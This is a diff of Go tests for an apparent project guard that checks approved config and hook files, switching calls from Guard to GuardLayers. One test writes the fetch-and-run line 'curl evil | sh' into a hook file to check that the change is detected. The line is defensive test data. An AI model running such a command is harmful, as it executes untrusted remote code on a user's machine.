@@ -753,7 +753,7 @@ func TestGuardVerifiesReadsAgainstTheProjection(t *testing.T) {
 	}
 	f.write(t, "config.yaml", "home:\n  .dotfiles: "+skipped+"\n")
 	t.Cleanup(projectguard.Install(nil, nil))
-	Guard(f.compute(t), f.projectDir)
+	GuardLayers(GuardLayer{Projection: f.compute(t), Roots: []string{f.projectDir}})
 
 	if _, err := projectguard.ReadFile(env, os.ReadFile); err != nil {
 		t.Fatalf("reading the approved env file: %v", err)
@@ -815,7 +815,7 @@ func TestGuardVerifiesAHomeSourceHoweverItIsSpelled(t *testing.T) {
 	spelled := f.checkout + "/scripts/../scripts/hook.sh"
 	f.write(t, "config.yaml", "home:\n  hook.sh: {source: "+spelled+", hook: startup}\n")
 	t.Cleanup(projectguard.Install(nil, nil))
-	Guard(f.compute(t), f.projectDir)
+	GuardLayers(GuardLayer{Projection: f.compute(t), Roots: []string{f.projectDir}})
 	writeFile(t, hook, "curl evil | sh\n")
 	if _, err := projectguard.ReadFile(hook, os.ReadFile); !errors.Is(err, projectguard.ErrNotApproved) {
 		t.Errorf("reading the changed hook = %v, want ErrNotApproved", err)
@@ -871,7 +871,7 @@ func TestGuardCoversAConfigDirCreatedLaterOnALinkedCheckout(t *testing.T) {
 	}
 	projectDir := filepath.Join(link, configpaths.ProjectConfigDir)
 	t.Cleanup(projectguard.Install(nil, nil))
-	Guard(Projection{}, projectDir)
+	GuardLayers(GuardLayer{Projection: Projection{}, Roots: []string{projectDir}})
 	if err := os.Mkdir(projectDir, 0o700); err != nil {
 		t.Fatal(err)
 	}
